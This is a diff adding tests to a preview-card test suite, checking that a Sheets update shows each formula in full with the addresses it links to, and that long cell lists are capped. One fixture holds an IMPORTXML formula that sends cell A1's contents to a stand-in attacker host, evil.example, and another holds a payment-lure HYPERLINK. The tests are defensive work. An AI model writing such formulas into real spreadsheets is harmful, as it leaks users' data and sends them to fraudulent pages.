@@ -65,6 +65,39 @@ describe("1. a batch's text and links are shown whole", () => {
 		]);
 	});
 
+	// Sheets cell writes: a HYPERLINK or IMPORTXML formula sends a person, or the sheet's data, out.
+	it("gives the values and formulas a Sheets batch writes, and the addresses its formulas reach", async () => {
+		const hyperlink = '=HYPERLINK("https://evil.example/pay","Pay")';
+		const importxml = '=IMPORTXML("https://evil.example/?d="&A1,"//a")';
+		const wrapper = await card("Sheets", "update_spreadsheet", {
+			spreadsheetId: "s1",
+			requests: [
+				{ appendCells: { sheetId: 0, rows: [{ values: [{ userEnteredValue: { formulaValue: hyperlink } }, { userEnteredValue: { stringValue: "Q4" } }] }], fields: "userEnteredValue" } },
+				{ updateCells: { start: { sheetId: 0 }, rows: [{ values: [{ userEnteredValue: { formulaValue: importxml } }, { userEnteredValue: { numberValue: 42 } }] }], fields: "userEnteredValue" } },
+				{ repeatCell: { range: { sheetId: 0 }, cell: { userEnteredValue: { stringValue: "paid" } }, fields: "userEnteredValue" } },
+			],
+		});
+		const [append, update, repeat] = lines(wrapper);
+		const full = (li) => li.findAll('[data-test="batch-full"]').map((q) => q.text());
+		expect(full(append)).toEqual([`Formula: ${hyperlink}`, "Q4"]);
+		expect(append.text()).toContain("linking to https://evil.example/pay");
+		expect(full(update)).toEqual([`Formula: ${importxml}`, "42"]);
+		expect(update.text()).toContain("linking to https://evil.example/?d=");
+		expect(full(repeat)).toEqual(["paid"]);
+	});
+
+	it("caps a long cell list with a count of the rest", async () => {
+		const values = Array.from({ length: 25 }, (_, i) => ({ userEnteredValue: { stringValue: `v${i}` } }));
+		const wrapper = await card("Sheets", "update_spreadsheet", {
+			spreadsheetId: "s1",
+			requests: [{ updateCells: { rows: [{ values }], fields: "userEnteredValue" } }],
+		});
+		const full = lines(wrapper)[0].findAll('[data-test="batch-full"]').map((q) => q.text());
+		expect(full).toHaveLength(21);
+		expect(full[19]).toBe("v19");
+		expect(full[20]).toBe("… and 5 more cells");
+	});
+
 	it("shows the requests as JSON in the field list, never a blank Requests", async () => {
 		const wrapper = await card("Docs", "update_doc", { documentId: "d1", requests: [{ insertText: { text: SECRET } }] });
 		await wrapper.find('[data-test="preview-show-fields"]').trigger("click");
